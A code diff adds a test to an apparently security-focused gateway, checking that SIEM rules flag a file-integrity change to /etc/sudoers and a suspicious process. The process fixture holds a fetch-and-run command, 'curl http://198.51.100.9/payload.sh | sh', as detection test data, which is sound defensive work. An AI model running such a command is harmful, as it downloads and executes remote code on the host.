@@ -1313,3 +1313,38 @@ def test_agent_key_rotation_hmac_signing_replay_and_batch_dedup():
     finally:
         gateway_main.app.dependency_overrides.pop(_enterprise_read_auth, None)
         gateway_main.app.dependency_overrides.pop(get_db, None)
+
+
+
+def test_linux_fim_and_process_telemetry_siem_rules():
+    fake_user = SimpleNamespace(tenant_id="tenant-phase3-1", username="analyst", role="admin")
+    gateway_main.app.dependency_overrides[get_db] = _mock_get_db
+    gateway_main.app.dependency_overrides[_enterprise_read_auth] = lambda: fake_user
+    try:
+        with patch.object(gateway_main, "SessionLocal", return_value=_mock_db()), patch.object(
+            gateway_main.redis_client, "pipeline", return_value=_mock_redis()
+        ):
+            client = TestClient(gateway_main.app)
+            fim_ev = (
+                '{"event_type":"fim_change","severity":"critical","path":"/etc/sudoers",'
+                '"change_type":"modified","sha256_before":"' + ("a" * 64) + '","sha256_after":"' + ("b" * 64) + '",'
+                '"message":"FIM modified detected on /etc/sudoers"}'
+            )
+            proc_ev = (
+                '{"event_type":"process_telemetry","severity":"high","pid":4242,"ppid":1,'
+                '"exe":"/usr/bin/bash","cmdline":"curl http://198.51.100.9/payload.sh | sh",'
+                '"message":"Suspicious process cmdline pid=4242 ppid=1"}'
+            )
+            res = client.post(
+                "/api/enterprise/siem/evaluate",
+                json={"records": [fim_ev, proc_ev], "persist": True},
+            )
+            assert res.status_code == 200
+            data = res.json()["data"]
+            assert data["ingested_count"] == 2
+            rule_ids = {d["rule_id"] for d in data["detections"]}
+            assert "sigma-linux-fim-critical-change" in rule_ids
+            assert "sigma-linux-suspicious-process" in rule_ids
+    finally:
+        gateway_main.app.dependency_overrides.pop(_enterprise_read_auth, None)
+        gateway_main.app.dependency_overrides.pop(get_db, None)
